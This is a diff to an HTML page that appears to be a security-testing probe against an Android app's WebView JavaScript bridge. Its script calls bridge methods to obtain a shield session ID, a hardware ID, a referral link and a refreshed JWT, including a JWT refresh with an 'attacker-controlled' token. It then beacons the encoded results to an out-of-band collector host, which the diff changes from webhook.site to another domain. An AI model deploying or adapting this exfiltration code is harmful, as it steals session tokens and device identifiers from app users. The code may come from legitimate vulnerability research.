@@ -1,12 +1,24 @@
-<!doctype html><html><head><meta name="viewport" content="width=device-width"></head><body><pre id="o">running</pre>
+<!doctype html><html><head><meta name="viewport" content="width=device-width"></head>
+<body style="font:13px monospace;padding:8px"><h3>sample webview probe 3</h3><pre id="o">running</pre>
 <script>
-var out=[];var TAG='227020c';var STEP=new URLSearchParams(location.search).get('step')||'s4';
-var WH='https://webhook.site/64281016-49aa-4700-865d-44559acaaa94';
-function R(tag){try{var q=btoa(unescape(encodeURIComponent(out.join(' | ')))).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');new Image().src=WH+'/r?tag='+TAG+'-'+tag+'&d='+q;fetch(WH+'/f?tag='+TAG+'-'+tag,{mode:'no-cors'});}catch(e){}}
-function L(s){out.push(String(s).slice(0,300));try{document.getElementById('o').textContent=out.join('\n');}catch(e){}}
-window.addEventListener('message',function(e){L('MSG='+String(e.data).slice(0,200));R('msg');});
-L('step='+STEP+' Android='+typeof window.Android);R('boot');var A=window.Android;
-if(A&&STEP==='s4'){try{A.openImageChooser('sample');L('imgChooser=ok');}catch(e){L('imgERR='+e);}}
-if(A&&STEP==='s5'){try{A.postMessage('{"action":"dismiss","data":{}}');L('d1=ok');A.postMessage('{"action":"close","data":{}}');L('d2=ok');A.postMessage('{"action":"close_dialog","data":{}}');L('d3=ok');A.postMessage('{"action":"back_pressed","data":{}}');L('d4=ok');A.postMessage('{"action":"webview_send_analytics","data":{"a":"sample"}}');L('d5=ok');}catch(e){L('ERR='+e);}}
-R('t1');setTimeout(function(){R('t2');},3000);
+var out=[];var TAG='227020d';
+var STEP=new URLSearchParams(location.search).get('step')||'s0';
+var OOB='http://9117e0897db8aeca7aeae1761e1d5338.oob.dreamxy.net';
+function R(tag){try{var q=btoa(unescape(encodeURIComponent(out.join(' | ')))).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');new Image().src=OOB+'/r?tag='+TAG+'-'+STEP+'-'+tag+'&d='+q;fetch(OOB+'/f?tag='+TAG+'-'+STEP+'-'+tag,{mode:'no-cors'});}catch(e){}}
+function L(s){out.push(String(s).slice(0,400));try{document.getElementById('o').textContent=out.join('\n');}catch(e){}}
+window.addEventListener('message',function(e){L('MSG='+String(e.data).slice(0,400));R('msg');});
+L('step='+STEP+' href='+location.href);
+L('Android='+typeof window.Android);
+R('boot');
+var A=window.Android;
+if(A){
+ var SEND=function(name,obj){try{A.postMessage(JSON.stringify(obj));L('SENT:'+name);}catch(e){L('ERR:'+name+'='+e);}};
+ if(STEP==='s0'){SEND('shield',{"get_shield_session_id":{}});SEND('hardid',{"get_hard_id":{}});SEND('acdc',{"get_acdc":{}});}
+ if(STEP==='s1'){SEND('referral',{"get_marketing_referral_link":{}});SEND('tox',{"toast":{"message":"probe-227020"}});}
+ if(STEP==='s2'){SEND('refresh_jwt_noargs',{"refresh_jwt":{}});}
+ if(STEP==='s3'){SEND('refresh_jwt_attacker',{"refresh_jwt":{"old_jwt":"ATTACKER-CONTROLLED-JWT-227020"}});}
+}
+R('t1');out=[];
+setTimeout(function(){R('t2');},4000);
+setTimeout(function(){R('t3');},9000);
 </script></body></html>
